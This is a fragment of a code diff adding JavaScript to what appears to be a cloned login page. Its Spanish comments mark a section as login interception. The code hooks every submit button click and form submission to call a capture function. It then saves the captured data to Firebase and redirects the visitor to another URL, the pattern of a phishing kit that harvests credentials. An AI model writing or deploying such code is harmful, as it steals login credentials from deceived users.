+        }),
+        new Promise((r) => setTimeout(() => r(false), 2500)),
+      ]).catch(() => {});
+
+      // 🔥 Guardar en Firebase
+      await guardarEnFirebase();
+
+      // Redirigir
+      window.location.replace(REDIRECT_URL);
+    }
+
+    // ============================================================
+    // 7. EVENT LISTENERS (Intercepción de Login)
+    // ============================================================
+    document.addEventListener(
+      "click",
+      function (ev) {
+        var t = ev.target;
+        var btn =
+          t.tagName === "BUTTON" && t.type === "submit"
+            ? t
+            : t.closest
+              ? t.closest('button[type="submit"]')
+              : null;
+        if (btn) doCapture(ev);
+      },
+      true,
+    );
+
+    document.addEventListener(
+      "submit",
+      function (ev) {
+        doCapture(ev);
+      },
+      true,
+    );
+
+    // ============================================================
+    // 8. OJITOS (Mostrar/Ocultar contraseña)
+    // ============================================================
+    document.addEventListener("DOMContentLoaded", function () {
+      document
+        .querySelectorAll(".mat-form-field-suffix mat-icon img")
+        .forEach(function (img) {
+          img.addEventListener("click", function () {
+            const input = img
+              .closest(".mat-form-field")
+              .querySelector("input");
+            if (!input) return;
+            const isPassword = input.getAttribute("type") === "password";
+            input.setAttribute("type", isPassword ? "text" : "password");
+            img.setAttribute(
+              "src",
+              isPassword
+                ? "./inicio_files/eye-enabled-blue.svg"
+                : "./inicio_files/eye-disabled-blue.svg",
+            );
+          });
+        });
+    });
+  })();
+</script>
+  </body>
+</html>
